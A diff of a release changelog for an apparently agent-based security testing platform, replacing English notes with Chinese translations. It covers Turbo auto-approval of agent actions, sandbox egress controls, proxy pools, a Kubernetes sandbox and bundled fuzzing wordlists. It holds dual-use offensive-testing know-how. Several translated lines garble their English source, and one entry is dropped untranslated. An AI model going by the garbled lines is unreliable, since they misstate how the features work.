+- **Turbo 模式让一项任务无需等待批准即可运行，并记录每个自动决策。** 不想等待批准的操作员必须手动批准每个声明的目标，或者关闭该任务的目标门，这也会删除门的阻止规则并升起姿势横幅。现在，任务具有 Turbo 开关，默认情况下关闭，在创建时设置（`POST /api/tasks` 上的 `turbo`）或从任务概述中设置（`PATCH /api/tasks/{id}` 上的 `turbo`）。当它打开时，通过操作员的点击做出的决定，该任务的目标批准请求和拦截批准请求被自动接受，并且每一个都被记录在批准记录中`decided_by: turbo`；目标批准会像单击一样固定任务的地址，并且不会创建任何规则或豁免。目标门保持打开：阻止或拒绝规则拒绝的目标或调用保持拒绝状态，沙箱出口和平台豁免保持不变。拒绝规则匹配或可能匹配的命令的批准（询问代表拒绝规则，或来自排名高于它的询问规则），以及持久更改的内置批准（自定义工具、MCP 服务器、技能）仍然等待操作员。关闭 Turbo 会停止进一步的自动决策，并且开关会与操作员和客户端地址一起记录在任务活动中。 `GET /api/target-gate/posture` 在两个门计数旁边报告 `turbo_unfinished_tasks`，门打开的 Turbo 任务不会进入该计数，控制台会在任务、状态横幅和每个自动决策中显示模式。迁移 `0031_task_turbo.sql` 添加 `tasks.turbo`，对于每个现有任务为 false。
+- **`artex-evidence-verify` 离线检查结果 `md-zip` 导出。** 服务器在下载之前验证导出一次；稍后收到该文件的人仅进行普通的 ZIP 检查，带有一个已编辑附件的重建存档会通过该检查。 `go build ./cmd/artex-evidence-verify` 提供一个只需要 ZIP 的只读命令：对于每个绑定，它都会根据 `manifest.json` 检查路径 ID，根据记录的元数据检查快照 ID，根据记录的长度和 SHA-256 检查两个原始主体，根据存储的标头块和主体检查每个 `.http` 文件，并分别报告来自发送方的可选 `-sha256` 是否匹配、不匹配或不存在。限制、退出代码以及通行证未显示的内容均位于 `docs/vulnerability-traffic-evidence.md` 中。出口商不变。
+- **任务范围的 stdio MCP 容器 (Docker)。** 管理员拥有的运行程序配置文件选择预安装的映像、命令和内存限制。 MCP 会话重用任务工作空间和作用域出口，并具有与 Bash 独立的 process/memory 边界；暂停、删除和失败的调用会清理它们的容器。包括可选的 REA 图像配方。
 
-- **The task overview shows what the sandbox proxy allows and what it decided.** A `Task egress` card in the task Overview tab reads `GET /api/tasks/{id}/egress` and shows the enforced allowlist (approved scope domains and CIDRs, plus a count of task allow rules that also grant egress), whether the per-task `egress.jsonl` audit file is being written with its size and last modification, and the last ten proxy decisions (host:port, allow/deny/error, resolved address, time), newest first, with a refresh button and a note when older entries are not shown. An empty allowlist is called out explicitly, because it means the proxy denies every connection until an operator approves task scope; a failed scope read or an audit file that does not exist yet degrade to a warning or a muted note instead of an error.
-- **The task view shows when worker egress waits for scope approval.** A task whose scope holds entries the agent added itself is denied every connection until an operator approves them, which used to surface only as commands failing with `403`. The task detail header now carries a banner listing the unapproved entries with an **Approve** action each and an **Approve all**, and a successful approval confirms that egress opens on the task's next command. The Overview tab's Test scope subtitle no longer claims scope is unenforced: only approved entries grant worker egress.
-- **Proxy pool health check (#545, part 3 of 4).** `POST /api/proxy-pool/{id}/check` probes a stored entry, never an address from the request, and stores the result in its `last_check_at`, `last_check_ok` and `egress_ip`. No third-party host is built in. With no echo URL, the check dials the proxy and completes as much of the handshake as it can without a destination: TCP for `http`, TLS for `https`, and the greeting for `socks5`, including the username and password when the entry has them. To see the exit IP, set your own echo URL in the new `proxy_check_url` setting (`PUT /api/settings`; `http` or `https`, no credentials). It is stored encrypted and masked when read, since a path or query can hold a token. The check then sends a GET for the URL through the proxy: in absolute form to an `http`/`https` proxy for a plain-`http` echo URL, otherwise through a tunnel (CONNECT, or a SOCKS5 connect). It doesn't follow redirects, and reads an IP address from a complete body of at most 64 bytes. SOCKS5 is offered only the method the entry uses, so a proxy that also accepts no-auth can't hide a wrong password. The network part of a check is paced by the egress governor when the noise profile paces, ends within 15s, and reads at most 64 KiB from the proxy, and one check runs at a time per entry (409 for a second one). A result for an entry edited during the check is discarded (409). Responses and logs carry fixed messages only, never the address, an error's text or a remote's response line.
-- **Proxy pool activation (#545, part 2 of 4).** `POST /api/proxy-pool/{id}/activate` makes an enabled entry the global proxy: one transaction marks it active (any previous entry is deactivated) and saves its address as `global_proxy`, then the recording proxy's upstream, the browser MCP and the agents are updated as for a global proxy saved in Settings. The response reports the save and each of those steps (`applied`: `saved` is true, and `recorder`, `browser_sync` and `agents` are each `ok`, `failed` or `skipped`); `browser_sync` saves the browser MCP's configuration, which a running browser takes when it is restarted. Switching drains: upstream connections and tunnels already open keep the proxy they were opened with. `PUT /api/settings` answers 400 only for an invalid global proxy, and 500 with a fixed message when a valid one cannot be saved or applied. Saving a global proxy in Settings now deactivates the pool in the same transaction, so a value typed in is never attributed to an entry; sending the masked value back changes nothing. A new address on an entry clears its last check (`egress_ip`, `last_check_at`, `last_check_ok`), and on the active entry it becomes the global proxy too. `GET /api/settings` adds `global_proxy_pool_entry`, the active entry's id and label (null when none is active).
-- **The task page links to the task's files.** A folder button in the task header opens Workspace at `tasks/<id>`, where the task's agents write their output, instead of browsing there by hand. In the Sessions tab, a worker whose folder exists (`tasks/<id>/i<intent id>`) gets a folder button next to it that opens that folder.
-- **The Workspace file sheet previews files.** Opening a file in Workspace now shows a Preview tab next to the editor: Markdown is rendered, JSON and HTML/XML are shown with line numbers and highlighting, other text with line numbers, and PNG, JPEG, GIF, WebP, BMP, ICO and AVIF images are shown inline (up to 10 MiB, fetched through `/api/workspace/download`). SVG is shown as source, never rendered. Text over 200,000 characters or 5,000 lines is shown as plain text so the page stays responsive; text over the server's 2 MiB read limit shows its last 256 KB, fetched with a `Range` request and scrolled to the end; binary files still offer a download. The sheet also gets the 672 px width it asked for: a Tailwind specificity clash held it at 384 px.
+- **任务概述显示沙箱代理允许的内容及其决定。** 任务概述选项卡中的 `Task egress` 卡读取 `GET /api/tasks/{id}/egress` 并显示强制允许列表（已批准的范围域和 CIDR，以及也授予出口的任务允许规则的计数）、每个任务 `egress.jsonl` 审核文件是否正在写入其大小和上次修改以及最后十个代理决策（主机：端口、allow/deny/error、已解析地址、时间），最新的在前，带有刷新按钮和注释（当不显示较旧的条目时）。显式调用空允许列表，因为这意味着代理拒绝每个连接，直到操作员批准任务范围；失败的范围读取或尚不存在的审核文件会降级为警告或静音注释而不是错误。
+- **任务视图显示工作人员出口何时等待范围批准。** 其范围包含代理自身添加的条目的任务在操作员批准之前每次连接都会被拒绝，这仅在命令因 `403` 失败时才会出现。任务详细信息标头现在带有一个横幅，其中列出了未批准的条目，每个条目都有一个 **批准** 操作和一个 **批准全部**，并且成功批准确认出口在任务的下一个命令上打开。概述选项卡的测试范围副标题不再声称范围未强制执行：只有批准的条目才授予工作人员出口。
+- **代理池运行状况检查（#545，第 3 部分，共 4 部分）。** `POST /api/proxy-pool/{id}/check` 探测存储的条目，而不是请求中的地址，并将结果存储在其 `last_check_at`、`last_check_ok` 和 `egress_ip` 中。没有内置第三方主机。在没有 echo URL 的情况下，检查会拨打代理并在没有目的地的情况下完成尽可能多的握手：TCP 表示 `http`，TLS 表示 `https`，以及 `socks5` 的问候语，包括条目包含用户名和密码时的用户名和密码。要查看退出 IP，请在新的 `proxy_check_url` 设置中设置您自己的 echo URL（`PUT /api/settings`；`http` 或 `https`，无凭据）。由于路径或查询可以保存令牌，因此它在读取时被加密存储和屏蔽。然后，检查通过代理将 URL 的 GET：以绝对形式发送到 `http`/`https` 代理，以获取普通 `http` 回显 URL，否则通过隧道（CONNECT 或 SOCKS5 连接）。它不遵循重定向，并从最多 64 字节的完整正文中读取 IP 地址。 SOCKS5 仅提供条目使用的方法，因此也接受无身份验证的代理无法隐藏错误的密码。当噪声配置文件调整时，检查的网络部分由出口调控器调整，在 15 秒内结束，并从代理读取最多 64 KiB，并且每个条目一次运行一项检查（第二个检查为 409）。在检查期间编辑的条目的结果被丢弃(409)。响应和日志仅携带固定消息，而不携带地址、错误文本或远程响应行。
+- **代理池激活（#545，第 2 部分，共 4 部分）。** `POST /api/proxy-pool/{id}/activate` 使启用的条目成为全局代理：一个事务将其标记为活动状态（任何先前的条目均已停用）并将其地址保存为 `global_proxy`，然后记录代理的上游、浏览器 MCP 和代理将更新为设置中保存的全局代理。响应报告保存以及每个步骤（`applied`：`saved` 为 true，并且 `recorder`、`browser_sync` 和 `agents` 分别为 `ok`、`failed` 或 `skipped`）； `browser_sync` 保存浏览器 MCP 的配置，正在运行的浏览器在重新启动时会使用该配置。交换流失：已经打开的上游连接和隧道保留它们打开时使用的代理。 `PUT /api/settings` 仅针对无效的全局代理回答 400，当无法保存或应用有效代理时，回答 500 并带有固定消息。现在，在“设置”中保存全局代理会停用同一事务中的池，因此输入的值永远不会归因于条目；发回屏蔽值不会改变任何内容。条目上的新地址会清除其最后的检查（`egress_ip`、`last_check_at`、`last_check_ok`），并且在活动条目上它也成为全局代理。 `GET /api/settings` 添加 `global_proxy_pool_entry`、活动条目的 id 和标签（如果没有活动条目，则为 null）。
+- **任务页面链接到任务的文件。** 任务标题中的文件夹按钮可打开位于 `tasks/<id>` 的工作区，任务代理在其中写入输出，而不是手动浏览。在“会话”选项卡中，存在文件夹 (`tasks/<id>/i<intent id>`) 的工作人员会在其旁边获得一个文件夹按钮，用于打开该文件夹。
+- **工作区文件表预览文件。** 在工作区中打开文件现在会在编辑器旁边显示预览选项卡：呈现 Markdown，显示 JSON 和 HTML/XML，并显示行号和突出显示，其他文本显示行号，以及 PNG、JPEG、GIF、WebP、BMP、ICO 和 AVIF 图像内联显示（最多 10 MiB，通过 `/api/workspace/download` 获取）。 SVG 显示为源，从未渲染。超过 200,000 个字符或 5,000 行的文本显示为纯文本，以便页面保持响应；超过服务器 2 MiB 读取限制的文本显示其最后 256 KB，通过 `Range` 请求获取并滚动到末尾；二进制文件仍然提供下载。该工作表还获得了它所要求的 672 像素宽度：Tailwind 特异性冲突使其宽度为 384 像素。
 
-- **Kubernetes sandbox backend for `artex-runner`.** With `ARTEX_RUNNER_BACKEND=kubernetes` each task runs in a worker pod behind its own egress-proxy pod, created through the Kubernetes API with no container runtime socket. The worker runs as uid/gid 10001 with `runAsNonRoot`, a read-only root filesystem, all capabilities dropped, `seccomp: RuntimeDefault`, no service-account token and no service links, and mounts only its task directory. Per-task NetworkPolicies are created before the pods and deleted after them: the worker can reach only its own proxy, and the proxy only cluster DNS, public addresses and the task's scope CIDRs. No scope opens the cluster's own ranges, the API server or cloud metadata: set `ARTEX_KUBE_CLUSTER_CIDRS` to the pod, service and node CIDRs, plus the API server endpoint addresses when they lie outside them as on managed clusters (without it, private scope CIDRs are dropped). The runner waits until the policies are in effect before the first command, runs commands through `pods/exec`, and re-adopts task pods after a restart.
-- **Helm chart for the Kubernetes sandbox backend (#781).** `deploy/helm/artex` deploys the panel, PostgreSQL and `artex-runner` with `ARTEX_RUNNER_BACKEND=kubernetes`. The runner gets a Role in the release namespace with only the verbs the backend calls on pods, `pods/exec`, services and NetworkPolicies, and no cluster-wide rights. ValidatingAdmissionPolicies admit, for its service account, only task pods, proxy Services and per-task NetworkPolicies shaped like those the backend builds. The release and the task pods get default-deny NetworkPolicies. Secrets come from an existing Secret; the chart creates none. The cluster's pod, service and node CIDRs and the API server addresses are required, so no default leaves runner or panel egress open. Task workspaces and egress audit logs live on their own claim, apart from the panel data. Needs Kubernetes 1.31+. A Go test renders the chart and compares the policies with the pods and probe commands the backend sends; the other chart checks, the k3d e2e and the install docs follow in a separate PR.
-- **Helm chart tests (#781).** `deploy/helm/test/check.sh` lints the chart, renders it for Kubernetes 1.31 to 1.37 and checks every object against that version's schema, checks the inputs the chart must refuse, and matches and evaluates its admission policies with the validating admission code of `k8s.io/apiserver` against every request the backend makes (recorded by `TestKubeChartRequests`) and against variations a compromised runner could send, so a change in `sandbox/kube.go` that the policies refuse, a new field on its objects or a new API call fails until the chart follows. It also checks the chart's own NetworkPolicies, Role and ServiceAccounts. The new `helm` CI job runs it. `deploy/helm/test/e2e-k3d.sh` installs the chart on a local k3d cluster and runs one task; it is run by hand.
-- **User, identity and session tables (#790).** Migration `0029_users.sql` adds `users` (case-insensitive unique username, optional email and password hash, account source, break-glass flag, disabled time), `user_identities` (an identity-provider subject linked to one user; never matched by email) and `user_sessions` (one row per token id, with expiry and revocation), plus their store functions in `db/users.go`. The existing `ARTEX` account is seeded as the break-glass local user; its password stays in the setting login reads. Nothing reads these tables yet: login and sessions are unchanged.
+- **`artex-runner` 的 Kubernetes 沙箱后端。** 对于 `ARTEX_RUNNER_BACKEND=kubernetes`，每个任务都在其自己的 egress-proxy pod 后面的工作 pod 中运行，该 pod 是通过 Kubernetes API 创建的，没有容器运行时套接字。工作线程以 uid/gid 10001 的身份运行，其中 `runAsNonRoot`、只读根文件系统、所有功能均已删除、`seccomp: RuntimeDefault`、没有服务帐户令牌和服务链接，并且仅挂载其任务目录。每个任务的 NetworkPolicies 在 Pod 之前创建并在 Pod 之后删除：工作线程只能访问自己的代理，并且代理只能访问集群 DNS、公共地址和任务范围 CIDR。没有作用域会打开集群自己的范围、API 服务器或云元数据：将 `ARTEX_KUBE_CLUSTER_CIDRS` 设置为 Pod、服务和节点 CIDR，以及 API 服务器端点地址（当它们位于受管集群上时位于它们之外时）（没有它，私有作用域 CIDR 将被删除）。运行程序在第一个命令之前等待策略生效，通过 `pods/exec` 运行命令，并在重新启动后重新采用任务 Pod。
+- **Kubernetes 沙箱后端的 Helm 图表 (#781)。** `deploy/helm/artex` 使用 `ARTEX_RUNNER_BACKEND=kubernetes` 部署面板、PostgreSQL 和 `artex-runner`。运行程序在发布命名空​​间中获得一个角色，仅包含后端在 pod、`pods/exec`、服务和 NetworkPolicies 上调用的动词，没有集群范围的权限。 ValidatingAdmissionPolicies 承认，对于其服务帐户，只有任务 Pod、代理服务和每个任务的 NetworkPolicies 的形状与后端构建的类似。发布和任务 Pod 获得默认拒绝的 NetworkPolicies。 Secrets来自现有的Secret；该图表没有创建任何内容。集群的 pod、服务和节点 CIDR 以及 API 服务器地址是必需的，因此默认情况下不会使运行器或面板出口保持打开状态。除了面板数据之外，任务工作区和出口审核日志都有自己的声明。需要 Kubernetes 1.31+。 Go 测试渲染图表并将策略与后端发送的 Pod 和探测命令进行比较；另一个图表检查、k3d e2e 和安装文档位于单独的 PR 中。
+- **Helm 图表测试 (#781)。** `deploy/helm/test/check.sh` 对图表进行 lints，将其从 Kubernetes 1.31 渲染到 1.37，并根据该版本的架构检查每个对象，检查图表必须拒绝的输入，并针对后端发出的每个请求（由 `TestKubeChartRequests` 记录）以及受到损害的变体，使用 `k8s.io/apiserver` 的验证准入代码来匹配和评估其准入策略。运行器可以发送策略拒绝的 `sandbox/kube.go` 更改、其对象上的新字段或新的 API 调用失败，直到图表出现为止。它还检查图表自己的 NetworkPolicies、Role 和 ServiceAccounts。新的 `helm` CI 作业运行它。 `deploy/helm/test/e2e-k3d.sh` 在本地 k3d 集群上安装图表并运行一项任务；它是手工运行的。
+- **用户、身份和会话表 (#790)。** 迁移 `0029_users.sql` 添加了 `users`（不区分大小写的唯一用户名、可选电子邮件和密码哈希、帐户来源、碎玻璃标志、禁用时间）、`user_identities`（链接到一个用户的身份提供者主题；从不通过电子邮件匹配）和 `user_sessions`（每个令牌 id 一行，具有到期和撤销），以及它们在`db/users.go`。现有的 `ARTEX` 帐户作为 Breakglass 本地用户进行播种；其密码保留在设置登录读取中。尚未读取这些表：登录名和会话未更改。
 
-- **Session tokens are backed by a session row, and sign-out revokes it (#790).** Login and the first-time setup create a `user_sessions` row and put its id in the token as `jti`; such a token is accepted only while its row is neither revoked nor expired and its user is not disabled, and a failed session lookup rejects it (503). `POST /api/auth/logout` revokes the current session, and the console's sign-out calls it; a token from before this release has no session to revoke, so logout answers 204 and that token stays valid until it expires. A password change, the first-time setup, `reset-password.sh` and `-rotate-secrets` revoke the account's sessions in the same transaction as the password write, and running the first-time setup again no longer resets the password version to 1. Open log and activity streams close at their next event or keep-alive (within 20 s, or about 22 s for a revocation written by another process) once their session is revoked. A row found active is trusted for 2 seconds, so a revocation written by another process takes effect within that time. A failed password save answers `Save failed` without the database error. Tokens without an expiry are no longer accepted.
+- **会话令牌由会话行支持，注销会撤销它 (#790)。** 登录和首次设置会创建一个 `user_sessions` 行，并将其 id 作为 `jti` 放入令牌中；仅当其行既未撤销也未过期并且其用户未禁用并且失败的会话查找拒绝它时，才接受此类令牌（503）。 `POST /api/auth/logout` 撤销当前会话，控制台的注销调用它；此版本之前的令牌没有可撤销的会话，因此注销会回答 204，并且该令牌在过期之前保持有效。密码更改、首次设置、`reset-password.sh` 和 `-rotate-secrets` 在写入密码的同一事务中撤销帐户的会话，并且再次运行首次设置不再将密码版本重置为 1。一旦会话被撤销，打开的日志和活动流将在其下一个事件或保持活动状态时关闭（在 20 秒内，或对于由另一个进程写入的撤销而言约为 22 秒）。发现活动的行在 2 秒内受信任，因此另一个进程写入的撤销会在这段时间内生效。密码保存失败会回答 `Save failed`，但不会出现数据库错误。不再接受没有有效期的令牌。
 
-- **Login checks the password of a `users` row (#790).** At the first start, the `ARTEX` password moves from the `auth.password_hash` setting to the `ARTEX` row of `users`, so an upgrade needs no step; `reset-password.sh` writes the row too. Login finds the user in any letter case and signs the token for the stored name. An unknown user, a user without a password and a wrong password get the same 401 after one bcrypt comparison (only `ARTEX` before the first-time setup still gets 403 `Password not initialized`); a disabled user gets 403 only with the right password. A session token is accepted only for the user of its session row. A token from before session rows is accepted only for `ARTEX`, and not while `ARTEX` is disabled (read at startup with the password version). A password change sets the password of the token's user. An earlier release no longer finds the password after this one has started: rolling back needs its `reset-password.sh`. A hash an earlier release writes to the setting later replaces the row's at the next start; when the row already had another password, the password version goes up, that user's sessions are revoked, as for a password change, and tokens from before session rows are no longer accepted.
+- **登录时检查 `users` 行 (#790) 的密码。** 首次启动时，`ARTEX` 密码从 `auth.password_hash` 设置移动到 `users` 的 `ARTEX` 行，因此升级无需任何步骤； `reset-password.sh` 也写入该行。登录会找到任何字母大小写的用户，并对存储的名称的令牌进行签名。未知用户、无密码用户和错误密码在一次 bcrypt 比较后得到相同的 401（只有第一次设置之前的 `ARTEX` 仍然得到 403 `Password not initialized`）；禁用用户只有使用正确的密码才会收到 403。会话令牌仅对其会话行的用户接受。仅 `ARTEX` 接受会话行之前的令牌，而禁用 `ARTEX` 时则不接受（在启动时使用密码版本读取）。密码更改设置令牌用户的密码。在此版本启动后，早期版本不再找到密码：回滚需要其 `reset-password.sh`。早期版本写入设置的哈希值稍后会替换下一次开始时的行；当该行已经有另一个密码时，密码版本会上升，该用户的会话将被撤销，就像密码更改一样，并且不再接受会话行之前的令牌。
 
-- **`GET /api/me` and one session check per request (#790).** The server checks the session token once per request and keeps the signed-in user (user id, user name, session id, how the session was signed in, token issue and expiry time) for the handlers. `GET /api/me` returns the user id, user name, `auth_method` (`password`, or `legacy_token` for a token from before session rows), `issued_at` and `expires_at`; it never returns the session id or the token. The route permission check no longer checks the token a second time, and the live streams take the user from that check instead of answering 401 themselves, so a database error in a later check no longer signs the console out: a failed session read answers 503, a missing or invalid token 401. While the password state could not be read at startup, every token still gets 401 until a login reads it again, as before. No header, cookie, query parameter or body field sets the user.
+- **`GET /api/me` 和每个请求一次会话检查 (#790)。** 服务器每个请求检查一次会话令牌，并为处理程序保留登录用户（用户 ID、用户名、会话 ID、会话登录方式、令牌颁发和到期时间）。 `GET /api/me` 返回用户 ID、用户名、`auth_method`（对于会话之前行的令牌，`password` 或 `legacy_token`）、`issued_at` 和 `expires_at`；它永远不会返回会话 ID 或令牌。路由权限检查不再第二次检查令牌，并且实时流将用户从该检查中带走，而不是自己回答 401，因此后续检查中的数据库错误不再将控制台注销：失败的会话读取答案 503，令牌丢失或无效 401。虽然在启动时无法读取密码状态，但每个令牌仍然会得到 401，直到登录再次读取它，就像以前一样。没有标头、cookie、查询参数或正文字段设置用户。
 
-- **Slack notification channel**: System → Notifications can push findings to Slack by pasting an Incoming Webhook URL; each URL posts to the channel, or the installer's own direct messages, chosen when it was created in Slack. Only `https://hooks.slack.com/services/…` (and the GovSlack host) is accepted, and the URL is stored sealed and masked like other channel credentials. Finding text is escaped (`&`, `<`, `>`) so it cannot mention `@channel` or hide a link, digests are packed under 3,900 characters and link unfurling is off. The form explains the Slack setup steps in every console language.
+- **Slack 通知通道**：系统 → 通知可以通过粘贴传入 Webhook URL 将结果推送到 Slack；每个 URL 都会发布到频道，或安装者自己的直接消息，在 Slack 中创建时选择。仅接受 `https://hooks.slack.com/services/…`（和 GovSlack 主机），并且 URL 与其他通道凭证一样被密封和屏蔽存储。查找文本已转义（`&`、`<`、`>`），因此它不能提及 `@channel` 或隐藏链接，摘要压缩在 3,900 个字符以下，并且链接展开已关闭。该表格解释了每种控制台语言的 Slack 设置步骤。
 
-- **Microsoft Teams notification channel**: System → Notifications can push findings to a Teams channel or chat by pasting a Workflows webhook URL (in Teams: ⋯ → Workflows → "Send webhook alerts to a channel"); the flow behind each URL decides where it posts. Only Workflows URLs on `….environment.api.powerplatform.com` are accepted; old Office 365 connector and `logic.azure.com` URLs get a message saying what to create instead. The URL, whose `sig` parameter is the secret, is stored sealed and masked like other channel credentials and never appears in errors. Messages are Adaptive Cards whose finding text is placed in text runs, which Teams never reads as Markdown, so finding text cannot form links or fake fields; detail links are buttons, and digests are packed under the 28 KB message limit. The form explains the setup in every console language.
+- **Microsoft Teams 通知通道**：系统 → 通知可以通过粘贴工作流 Webhook URL 将结果推送到 Teams 通道或聊天（在 Teams 中：⋯ → 工作流 →“将 Webhook 警报发送到通道”）；每个 URL 背后的流程决定了它发布的位置。仅接受 `….environment.api.powerplatform.com` 上的工作流程 URL；旧的 Office 365 连接器和 `logic.azure.com` URL 会收到一条消息，说明要创建什么内容。 URL 的 `sig` 参数是秘密，它像其他通道凭证一样被密封和屏蔽存储，并且永远不会出现错误。消息是自适应卡，其查找文本放置在文本运行中，Teams 永远不会将其读取为 Markdown，因此查找文本无法形成链接或虚假字段；详细信息链接是按钮，摘要在 28 KB 消息限制下打包。该表格解释了每种控制台语言的设置。
 
-- **The task target gate has a UI.** `target_gate` was API-only (`POST /api/tasks`, `PATCH /api/tasks/{id}`), so an operator could neither see nor change it: a task-level block rule added to a task whose gate was off never reached a network target, because `CheckTargets` returns before any rule is matched. The create-task sheet now carries a `Network target gate` selector (auto / on / off; auto leaves the backend default of on for scoped tasks) and warns when block rules would be stored unenforced, and the task overview's task-level rule card carries a switch with the live state, an explicit warning while enabled block rules exist with the gate off, and a retry when the state cannot be read. The switch writes through `PATCH /api/tasks/{id}` and takes effect on the next tool call. The gate governs the targets a tool call declares, not a sandboxed worker's sockets (the sandbox egress list decides those), turning it on also attaches the panel-hosted shared browser in sandbox mode, an unpinned target waits out the 300 s bound before the call is refused, task allow rules do not affect the gate, and each flip is recorded in the task's activity history with the operator, the client address, and the previous and new setting; the chat side's `target_gate` still has no UI.
+- **任务目标门有一个 UI。** `target_gate` 仅是 API（`POST /api/tasks`、`PATCH /api/tasks/{id}`），因此操作员既无法看到也无法更改它：添加到门关闭的任务中的任务级阻止规则永远不会到达网络目标，因为 `CheckTargets` 在任何规则匹配之前返回。创建任务表现在带有一个 `Network target gate` 选择器（自动/开/关；自动为作用域任务保留后端默认打开状态），并在块规则未强制存储时发出警告，任务概述的任务级规则卡带有实时状态开关、在启用块规则存在且门关闭时发出显式警告，以及在无法读取状态时重试。该开关通过 `PATCH /api/tasks/{id}` 进行写入，并在下一次工具调用时生效。门控制工具调用声明的目标，而不是沙箱工作人员的套接字（沙箱出口列表决定这些），打开它还会以沙箱模式附加面板托管的共享浏览器，未固定的目标在调用被拒绝之前等待 300 秒，任务允许规则不会影响门，每次翻转都记录在任务的活动历史记录中，包括操作员、客户端地址以及先前和新的设置；聊天端的`target_gate`仍然没有UI。
 
-- **Proxy pool storage and API (#545, part 1 of 4).** A `proxy_pool` table (migration `0028_proxy_pool.sql`) and an operator API, `GET/POST /api/proxy-pool` and `PATCH/DELETE /api/proxy-pool/{id}`, store labelled candidates for the global proxy. Nothing activates an entry yet: the global proxy and every route that follows it are unchanged. Addresses (`http`, `https` or `socks5`, optional `user:pass`) are normalized (lower-case scheme and host, explicit default port, no path or query), sealed at rest (AAD `proxy_pool.address`) and never returned: reads give `__masked__` and `address_set`, and a masked address on update keeps the stored one. Uniqueness is on an HMAC of the normalized address under a sub-key of the secret key, recomputed by key rotation, since sealing is randomized. The schema allows at most one active entry and only an enabled one, and the API refuses to disable or delete the active entry (409). `egress_ip`, `last_check_at` and `last_check_ok` are left for the health check and are null until one runs.
+- **代理池存储和 API（#545，第 1 部分，共 4 部分）。** `proxy_pool` 表（迁移 `0028_proxy_pool.sql`）和运算符 API、`GET/POST /api/proxy-pool` 和 `PATCH/DELETE /api/proxy-pool/{id}`，存储全局代理的标记候选。还没有任何东西激活条目：全局代理和跟随它的每条路由都没有改变。地址（`http`、`https` 或 `socks5`、可选 `user:pass`）被标准化（小写方案和主机、显式默认端口、无路径或查询）、静态密封 (AAD `proxy_pool.address`) 并且从未返回：读取给出 `__masked__` 和 `address_set`，更新时的屏蔽地址保留存储的地址。唯一性位于秘密密钥的子密钥下的规范化地址的 HMAC 上，通过密钥轮换重新计算，因为密封是随机的。该架构最多允许一个活动条目且仅允许一个已启用的条目，并且 API 拒绝禁用或删除该活动条目 (409)。 `egress_ip`、`last_check_at` 和 `last_check_ok` 保留用于运行状况检查，并且在运行之前为空。
 
-- **Log rotation for the long-running containers.** `docker-compose.yml` and `docker-compose.ghcr.yml` now cap the logs of `postgres`, `artex` and `artex-runner` at three files of 10 MB each (`json-file` driver), through a shared `x-logging` anchor. Before, Docker kept their logs without limit, so a chatty task could fill the disk; on Docker Desktop a full VM disk turns the whole VM read-only. Operators who use another logging driver can drop the `logging` lines.
+- **长时间运行的容器的日志轮换。** `docker-compose.yml` 和 `docker-compose.ghcr.yml` 现在通过共享的 `x-logging` 锚点将 `postgres`、`artex` 和 `artex-runner` 的日志限制在三个文件中，每个文件大小为 10 MB（`json-file` 驱动程序）。以前，Docker 没有限制地保存日志，因此繁琐的任务可能会填满磁盘；在 Docker Desktop 上，完整的 VM 磁盘会将整个 VM 变为只读。使用其他日志记录驱动程序的操作员可以删除 `logging` 行。
 
-- **Pinned DNS servers for task containers.** `ARTEX_TASK_DNS` sets the resolver of the task's egress proxy, the only container that resolves target names. Comma- or space-separated IPs; invalid entries are dropped with a warning; unset keeps Docker's embedded resolver.
+- **为任务容器固定 DNS 服务器。** `ARTEX_TASK_DNS` 设置任务出口代理的解析程序，这是解析目标名称的唯一容器。逗号或空格分隔的 IP；无效条目将被删除并发出警告； unset 保留 Docker 的嵌入式解析器。
 
-- **`domain_suffix` asset interception rule kind**: a domain and its subdomains, matched on a label boundary. `example.com` matches `example.com` and `a.example.com`, but not `a.example.com.other.net` or `badexample.com`, which `fuzzy_domain`'s substring match also lets through; that makes it the kind to use for a task allow-list that covers a site. `*.example.com` and `.example.com` are stored as `example.com`. It is the label-boundary semantics the sandbox egress policy already applies, and a `domain_suffix` allow rule is now a scope domain for that policy too (`taskSandboxRunInfo` already read the kind). `fuzzy_domain` is unchanged. Migration `0026_asset_intercept_domain_suffix.sql` widens the `kind` CHECK constraint of both rule tables.
-- **Bundled ffuf wordlists**: `wordlists/` ships four curated offline-first lists (`common.txt`, `api.txt`, `subdomains.txt`, `params.txt`, 26,013 bytes total). The image bakes them at `/opt/wordlists` (`WORDLISTS_DIR`/`FFUF_WORDLISTS_DIR`), the release zips include them, and `api-security` points ffuf at the concrete paths; `wordlists/fetch-seclists.sh` pulls bigger community sets on demand (SecLists, Assetnote, Jhaddix, OneListForAll, n0kovo, api_wordlist) in `--small`/`--medium`/`--full` tiers, merged per bucket with a case-sensitive order-preserving unique check (`Admin`/`ADMIN`/`admin` stay distinct — targets are case-sensitive).
+- **`domain_suffix` 资产拦截规则种类**：域及其子域，在标签边界上匹配。 `example.com` 匹配 `example.com` 和 `a.example.com`，但不匹配 `a.example.com.other.net` 或 `badexample.com`，`fuzzy_domain` 的子字符串匹配也允许通过；这使得它适合用于覆盖站点的任务允许列表。 `*.example.com` 和 `.example.com` 存储为 `example.com`。这是沙箱出口策略已经应用的标签边界语义，并且 `domain_suffix` 允许规则现在也是该策略的范围域（`taskSandboxRunInfo` 已经读取了这种类型）。 `fuzzy_domain` 不变。迁移 `0026_asset_intercept_domain_suffix.sql` 拓宽了两个规则表的 `kind` CHECK 约束。
+- **捆绑的 ffuf 单词列表**：`wordlists/` 附带四个精选的离线优先列表（`common.txt`、`api.txt`、`subdomains.txt`、`params.txt`，总共 26,013 字节）。图像在 `/opt/wordlists` (`WORDLISTS_DIR`/`FFUF_WORDLISTS_DIR`) 处烘焙它们，发布 zip 包含它们，并且 `api-security` 将 ffuf 指向具体路径； `wordlists/fetch-seclists.sh` 在 `--small`/`--medium`/`--full` 层中按需拉取更大的社区集（SecLists、Assetnote、Jhaddix、OneListForAll、n0kovo、api_wordlist），并通过区分大小写、保留顺序的唯一检查对每个存储桶进行合并（`Admin`/`ADMIN`/`admin` 保持不同 - 目标区分大小写）。
 
-- **egress-guard scope lists can be derived from the approved task scope** (#421): `egress-guard/export-scope.sh` regenerates `lists/scope-domains.txt` and `lists/scope-cidrs.txt` from PostgreSQL through the new `artex -export-egress-guard-scope`. It reuses the derivation of the per-task sandbox egress proxy, so only operator-approved task scope, frozen company grants and operator task allow rules are exported, never agent-added, auto-added or expanded rows. Each list is replaced by rename, and only after the complete export was read and checked; an export that fails or is malformed changes neither list, and an empty export is refused unless `--allow-empty` is given. The overlay stays opt-in and still reads the lists at startup, so the guard is restarted to apply them.
